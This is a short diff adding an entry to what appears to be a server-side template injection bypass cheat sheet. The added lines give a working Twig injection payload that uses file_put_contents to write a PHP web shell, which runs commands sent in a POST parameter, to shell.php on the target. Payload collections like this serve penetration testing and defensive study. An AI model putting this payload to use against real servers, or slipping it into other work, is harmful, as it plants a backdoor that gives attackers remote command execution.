@@ -28,6 +28,13 @@ Useful resources:
 
 ## Bypasses
 
+Twig SSTI - invoking function with two parameters:
+
+```php
+// {{ {'param2':'param1'}|map('function')|join }}
+{{ {'<?php system($_POST["cmd"]);?>':'shell.php'}|map('file_put_contents')|join }}
+```
+
 FreeMarker sandbox bypass (path traversal):
 
 ```java
